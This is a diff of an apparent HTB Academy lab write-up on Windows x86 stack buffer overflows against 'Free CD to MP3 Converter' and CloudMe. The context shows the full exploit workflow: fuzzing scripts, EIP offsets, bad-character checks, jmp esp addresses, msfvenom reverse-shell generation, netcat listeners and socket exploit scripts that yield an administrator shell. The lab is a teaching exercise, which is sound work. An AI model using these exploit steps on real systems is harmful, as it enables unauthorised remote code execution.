@@ -124,7 +124,6 @@ xfreerdp /v:<target-IP> /u:htb-student /p:Academy_student!
 and will be reffered as 'RDP login to the target machine'.
 
 
-
 ### Debugging Windows Programs
 
 > **Lab Question (Page 2)**: Try to RDP into the Windows VM using one of the methods mentioned above, and apply what you learned in this module. When you try to attach to 'Free CD to MP3 Converter', what is the name of its process?
@@ -150,9 +149,6 @@ We go to file→ open:
 *_Figure 2.3 — Lab execution and output verification (Page 2)_*
 
 
-
-### Lets open File → Attach
-
 And select the 'Free CD to MP3 Converter', from the Desktop:
 
 →
@@ -173,7 +169,6 @@ Here we can see the name of the process – 'cdextract'.
 *_Figure 3.3 — Lab execution and output verification (Page 3)_*
 
 
-
 ### Fuzzing Parameters
 
 > **Lab Question (Page 4)**: Try to fuzz the program with '.wav' files of increments of 1000 bytes '1000, 2000, 3000...', and find the smallest payload size that crashes the program and overwrites EIP with '41414141'.
@@ -188,7 +183,6 @@ First, we will use powershell which creates a file 'fuzz.wav', and in it –
 ```bash
 python -c "print('A'*5000, file=open('fuzz.wav', 'w'))"
 ```
-
 
 
 Now lets open the 'Free CD to MP3 Converter' with the debugger, and we
@@ -206,9 +200,6 @@ And we proceed to encode the created 'fuzz' file:
 ![Figure 4.3 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p004_03.jpg)
 *_Figure 4.3 — Lab execution and output verification (Page 4)_*
 
-
-
-### Now
 
 Now:
 
@@ -236,7 +227,6 @@ the EIP register.
 *_Figure 5.2 — Lab execution and output verification (Page 5)_*
 
 
-
 ### Controlling EIP
 
 > **Lab Question (Page 6)**: If you find the value 'B5eB' in EIP after sending your pattern, what would be the EIP offset?
@@ -257,7 +247,6 @@ usr/share/metasploit-
 framework/tools/exploit/pattern_offset.rb -q 0x42356542
 
 
-
 Identifying Bad Characters:
 Question: Try to repeat what you learned in this section to identify all bad
 characters for our program. What is the total number of bad characters you
@@ -271,7 +260,6 @@ python --version
 ```
 
 
-
 Now, we will use the pre-installed python IDE to run the following script:
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p006_01.jpg)
@@ -280,9 +268,6 @@ Now, we will use the pre-installed python IDE to run the following script:
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p006_02.png)
 *_Figure 6.2 — Lab execution and output verification (Page 6)_*
 
-
-
-### def bad_chars()
 
 def bad_chars():
 all_chars = bytes([
@@ -330,9 +315,6 @@ f.write(payload)
 bad_chars()
 
 
-
-### intervals of 1000)
-
 the script, provided for us by the section's guide (I added the whole list of
 characters), snipped by the section's guide itself – confirms to us that the exact
 offet to EIP register is 4112 (we have only discovered the approximate offset by
@@ -348,13 +330,9 @@ And we run it, to create a file 'chars.wav' (we run the script in the desktop):
 *_Figure 8.2 — Lab execution and output verification (Page 8)_*
 
 
-
-### It will generate us list of bytes array
-
 #### Technical Methodology & Exploit Execution:
 
 ERC --bytearray
-
 
 
 It will generate us list of bytes array:
@@ -368,9 +346,6 @@ It will generate us list of bytes array:
 ![Figure 9.3 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p009_03.jpg)
 *_Figure 9.3 — Lab execution and output verification (Page 9)_*
 
-
-
-### to be used in the characters comparasion
 
 It will create us the files 'ByteArray_1.txt' and 'ByteArray_1.bin' in the desktop,
 to be used in the characters comparasion:
@@ -394,16 +369,11 @@ Its '0014F974'.
 *_Figure 10.3 — Lab execution and output verification (Page 10)_*
 
 
-
-### And back to the logs commands, we run the command
-
 #### Technical Methodology & Exploit Execution:
 
 ERC --compare 0014F974 C:\Users\htb-
 student\Desktop\ByteArray_1.bin
 To compare the stack with the bin file for comparasion:
-
-
 
 
 There are no characters missing, which makes the number of bad characters: 0.
@@ -416,7 +386,6 @@ There are no characters missing, which makes the number of bad characters: 0.
 
 ![Figure 11.3 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p011_03.jpg)
 *_Figure 11.3 — Lab execution and output verification (Page 11)_*
-
 
 
 ### Finding a Return Instruction
@@ -444,7 +413,6 @@ We run the search:
 *_Figure 12.2 — Lab execution and output verification (Page 12)_*
 
 
-
 ### Jumping to Shellcode
 
 > **Lab Question (Page 13)**: In the 'Documents' folder you will find a shortcut that runs the 'Free CD to MP3' program as admin. Try to use the exploit on it to get a command prompt as the admin user, and read the flag in the admin's Desktop.
@@ -461,7 +429,6 @@ nc -lnvp 4444
 ```
 
 
-
 Now, we will use msfvenom to generate windows reverse shell payload, as
 ```bash
 python syntax:
@@ -476,9 +443,6 @@ LPORT=4444 -f 'python'
 *_Figure 13.2 — Lab execution and output verification (Page 13)_*
 
 
-
-### We get the payload
-
 We get the payload:
 
 * *
@@ -486,14 +450,14 @@ We get the payload:
 *note – as the payload is specific for the attacking IP address 10.10.15.30, and
 port 4444, there is no need to include it all. *
 now we will use the python script, similar to the bad_chars script – to create a
-wav file with the generated payload (replace the <python payload> with the
+wav file with the generated payload (replace the &lt;python payload> with the
 generated payload above:
 from struct import pack
 
 def exploit():
-# msfvenom -p 'windows/exec' CMD='calc.exe' -f 'python'
+\# msfvenom -p 'windows/exec' CMD='calc.exe' -f 'python'
 -b '\x00'
-<python payload>
+&lt;python payload>
 
 offset = 4112
 buffer = b"A"*offset
@@ -515,9 +479,6 @@ exploit()
 *_Figure 14.2 — Lab execution and output verification (Page 14)_*
 
 
-
-### The script will generate a file 'exploit.wav'
-
 *
 *
 
@@ -537,11 +498,7 @@ using the debugger), and encode the exploit.wav:
 *_Figure 15.3 — Lab execution and output verification (Page 15)_*
 
 
-
-### Upon encoding – we get a shell
-
 Upon encoding – we get a shell:
-
 
 
 From here the path to obtain the flag is short:
@@ -554,7 +511,6 @@ From here the path to obtain the flag is short:
 
 ![Figure 16.3 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p016_03.jpg)
 *_Figure 16.3 — Lab execution and output verification (Page 16)_*
-
 
 
 ### Remote Fuzzing
@@ -580,9 +536,6 @@ Now lets go to the x32dgb attach:
 *_Figure 17.2 — Lab execution and output verification (Page 17)_*
 
 
-
-### powershell command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -604,9 +557,6 @@ program using the following python script:
 ![Figure 18.3 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p018_03.jpg)
 *_Figure 18.3 — Lab execution and output verification (Page 18)_*
 
-
-
-### def fuzz()
 
 import socket
 from struct import pack
@@ -638,9 +588,6 @@ Before we run it, we will attach the CloudMe Process on x32dbg:
 *_Figure 19.1 — Lab execution and output verification (Page 19)_*
 
 
-
-### Once attached, we will run the 'fuzzing.py'
-
 Once attached, we will run the 'fuzzing.py':
 
 The line 'breakpoint()' in the script, stops the iteration until a user input is
@@ -661,7 +608,6 @@ But on the 1500 bytes payload:
 *_Figure 20.3 — Lab execution and output verification (Page 20)_*
 
 
-
 ### Remote Exploitation
 
 > **Lab Question (Page 21)**: The above server has 'CloudMe' listening on port 8889. Try to use the exploit you built to get a reverse shell and read the flag on the user's Desktop.
@@ -678,7 +624,6 @@ nc -lnvp 4444
 ```
 
 
-
 Now, we will use msfvenom to generate windows reverse shell payload, as
 ```bash
 python syntax:
@@ -692,9 +637,6 @@ LPORT=4444 -f 'python'
 ![Figure 21.2 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p021_02.jpg)
 *_Figure 21.2 — Lab execution and output verification (Page 21)_*
 
-
-
-### our own msfvenom generated payload
 
 *
 *
@@ -728,9 +670,6 @@ suggests – the payload is for the listener in 10.10.15.10:1234, not our listen
 *_Figure 22.4 — Lab execution and output verification (Page 22)_*
 
 
-
-### Now lets run the script
-
 *
 *
 
@@ -754,7 +693,6 @@ Now all we have to do is to take the flag from the user's desktop:
 
 ![Figure 23.3 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p023_03.jpg)
 *_Figure 23.3 — Lab execution and output verification (Page 23)_*
-
 
 
 ### Capstone: Skills Assessment
@@ -781,9 +719,6 @@ Side machine:
 *_Figure 24.2 — Lab execution and output verification (Page 24)_*
 
 
-
-### After unzipping, we get the following files
-
 Lets RDP to the side machine, and get in there the 'assessment.zip':
 
 
@@ -805,9 +740,6 @@ connections (as we are told by the skill assessments instructions).
 ![Figure 25.3 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p025_03.jpg)
 *_Figure 25.3 — Lab execution and output verification (Page 25)_*
 
-
-
-### So lets prepare the python fuzzing script
 
 So lets prepare the python fuzzing script:
 import socket
@@ -840,9 +772,6 @@ target machine, all operations are currently performed on the side machine. *
 *_Figure 26.1 — Lab execution and output verification (Page 26)_*
 
 
-
-### The program will crash after 500 bytes
-
 The script will fuzz 50 bytes at every iteration. Lets run the script:
 
 The program will crash after 500 bytes:
@@ -854,7 +783,6 @@ For that, we will generate the payload with 'pattern_create.rb'in the pwnbox
 /usr/share/metasploit-
 framework/tools/exploit/pattern_create.rb -l 500 >
 pattern.txt
-
 
 
 We will create a second python script offset.py:
@@ -871,9 +799,6 @@ port = 21449
 ![Figure 27.2 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p027_02.jpg)
 *_Figure 27.2 — Lab execution and output verification (Page 27)_*
 
-
-
-### def offset()
 
 def offset():
 pattern = "<patten.txt payload here>".encode('utf-8')
@@ -893,9 +818,6 @@ Upon script execution:
 *_Figure 28.1 — Lab execution and output verification (Page 28)_*
 
 
-
-### in total that must be sent before reaching EIP
-
 We can observe that the EIP register value was modified to 70413670.
 
 We take the EIP value, and with the tool 'pattern_offset.rb' – located in
@@ -914,7 +836,6 @@ ERC --bytearray
 As we did in 'Identifying Bad Characters' section.
 
 
-
 And we will now run the following script as bad_chars.py:
 
 ![Figure 29.1 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p029_01.jpg)
@@ -923,9 +844,6 @@ And we will now run the following script as bad_chars.py:
 ![Figure 29.2 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p029_02.jpg)
 *_Figure 29.2 — Lab execution and output verification (Page 29)_*
 
-
-
-### def bad_chars()
 
 import socket
 from struct import pack
@@ -978,9 +896,6 @@ s.close()
 bad_chars()
 
 
-
-### And run it
-
 *
 *
 
@@ -999,9 +914,6 @@ We take the ESP (stack pointer register) value: '00EFFB48'
 *_Figure 31.3 — Lab execution and output verification (Page 31)_*
 
 
-
-### And run the compare on logs
-
 And run the compare on logs:
 ERC --compare 00EFFB48 C:\Users\htb-
 student\Desktop\ByteArray_1.bin
@@ -1013,7 +925,6 @@ Lets exploit the bad character from the check and run again:
 ERC --bytearray -bytes 0x00
 
 
-
 And in the desktop the file 'ByteArray_2.bin' appears:
 
 ![Figure 32.1 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p032_01.jpg)
@@ -1022,9 +933,6 @@ And in the desktop the file 'ByteArray_2.bin' appears:
 ![Figure 32.2 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p032_02.jpg)
 *_Figure 32.2 — Lab execution and output verification (Page 32)_*
 
-
-
-### And run the script again
 
 We will also remove the byte '0x00' from the 'bad_chars.py' script:
 
@@ -1046,9 +954,6 @@ student\Desktop\ByteArray_2.bin
 *_Figure 33.3 — Lab execution and output verification (Page 33)_*
 
 
-
-### Now we also remove it from the bad_chars.py' script
-
 Now we see the 0x0A is a bad character as well, lets create a new byte-array
 file, without that bad character as well
 
@@ -1068,9 +973,6 @@ Now we also remove it from the bad_chars.py' script:
 ![Figure 34.3 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p034_03.jpg)
 *_Figure 34.3 — Lab execution and output verification (Page 34)_*
 
-
-
-### Then – we run the bad_chars.py again
 
 And refresh debugger once again.
 Then – we run the bad_chars.py again:
@@ -1097,9 +999,6 @@ ERC --bytearray -bytes 0x00,0x0A,0x0D
 *_Figure 35.3 — Lab execution and output verification (Page 35)_*
 
 
-
-### → rerun
-
 →
 
 → rerun:
@@ -1125,9 +1024,6 @@ student\Desktop\ByteArray_4.bin
 *_Figure 36.4 — Lab execution and output verification (Page 36)_*
 
 
-
-### First, some module info
-
 #### Technical Methodology & Exploit Execution:
 
 And we search the command:
@@ -1139,9 +1035,6 @@ jmp esp
 ![Figure 37.2 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p037_02.jpg)
 *_Figure 37.2 — Lab execution and output verification (Page 37)_*
 
-
-
-### the bad characters
 
 We take the first one: 0X621014E3.
 
@@ -1177,14 +1070,11 @@ And prepare the final exploit script:
 *_Figure 38.4 — Lab execution and output verification (Page 38)_*
 
 
-
-### def exploit()
-
 import socket
 from struct import pack
 
 def exploit():
-<msfvenom payload>
+&lt;msfvenom payload>
 
 offset = 469
 buffer = b"A"*offset
@@ -1201,7 +1091,7 @@ s.close()
 ```bash
 exploit()
 ```
-replace the <msfvenom payload> with the payload generated above (as the
+replace the &lt;msfvenom payload> with the payload generated above (as the
 payload is specific for the listener in '10.10.15.74:4444', it was not included
 explicity).
 
@@ -1213,9 +1103,6 @@ The script was saved as 'exploit.py':
 ![Figure 39.1 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p039_01.png)
 *_Figure 39.1 — Lab execution and output verification (Page 39)_*
 
-
-
-### Now lets run the script
 
 *note – the address of the target machine was changed as it took me several
 sessions to complete the skill assessments. *
@@ -1237,9 +1124,6 @@ We have an administrator shell!
 ![Figure 40.2 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p040_02.jpg)
 *_Figure 40.2 — Lab execution and output verification (Page 40)_*
 
-
-
-### From here the path obtaining the flag is short
 
 From here the path obtaining the flag is short:
 
